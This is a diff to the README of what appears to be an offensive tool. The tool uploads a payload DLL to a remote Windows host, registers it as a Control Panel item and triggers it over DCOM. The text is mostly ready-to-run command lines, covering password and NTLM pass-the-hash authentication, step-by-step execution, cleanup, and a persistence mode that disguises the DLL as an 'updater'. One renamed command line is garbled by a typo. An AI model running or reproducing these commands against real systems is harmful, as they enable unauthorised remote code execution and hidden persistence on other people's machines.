@@ -60,7 +60,7 @@ pip install impacket
 ### Command Line Format
 
 ```
-python cpl_dcom_trigger.py [[domain/]username[:password]@]<target> [options]
+pythodcomcpl2dllexc.py [[domain/]username[:password]@]<target> [options]
 ```
 
 ### Actions
@@ -90,47 +90,47 @@ python cpl_dcom_trigger.py [[domain/]username[:password]@]<target> [options]
 
 ```bash
 # With password
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --execute --dll payload.dll
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --execute --dll payload.dll
 
 # With NTLM hash
-python cpl_dcom_trigger.py CORP/admin@192.168.1.10 -hashes :aad3b435b51404eeaad3b435b51404ee --execute --dll payload.dll
+python dcomcpl2dllexc.py CORP/admin@192.168.1.10 -hashes :aad3b435b51404eeaad3b435b51404ee --execute --dll payload.dll
 
 # Specify remote path
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --execute --dll payload.dll --remote-path 'C:\ProgramData\update.dll'
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --execute --dll payload.dll --remote-path 'C:\ProgramData\update.dll'
 ```
 
 ### Use Existing DLL on Target
 
 ```bash
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --execute --remote-path 'C:\Windows\Temp\existing.dll'
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --execute --remote-path 'C:\Windows\Temp\existing.dll'
 ```
 
 ### Step-by-Step Execution
 
 ```bash
 # 1. Upload DLL
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --upload --dll payload.dll
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --upload --dll payload.dll
 
 # 2. Register in registry
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --register --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name mycpl
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --register --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name mycpl
 
 # 3. Trigger via DCOM
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --trigger
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --trigger
 ```
 
 ### Cleanup
 
 ```bash
 # Remove registry entry and delete DLL
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --cleanup --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name mycpl
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --cleanup --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name mycpl
 ```
 
 ### Persistence Only (No Trigger)
 
 ```bash
 # Upload and register, but don't trigger - DLL will load when user opens Control Panel
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --upload --dll payload.dll
-python cpl_dcom_trigger.py CORP/admin:Password123@192.168.1.10 --register --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name updater
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --upload --dll payload.dll
+python dcomcpl2dllexc.py CORP/admin:Password123@192.168.1.10 --register --remote-path 'C:\Windows\Temp\xxxxxxxx.dll' --name updater
 ```
 
 ## Creating a Payload DLL
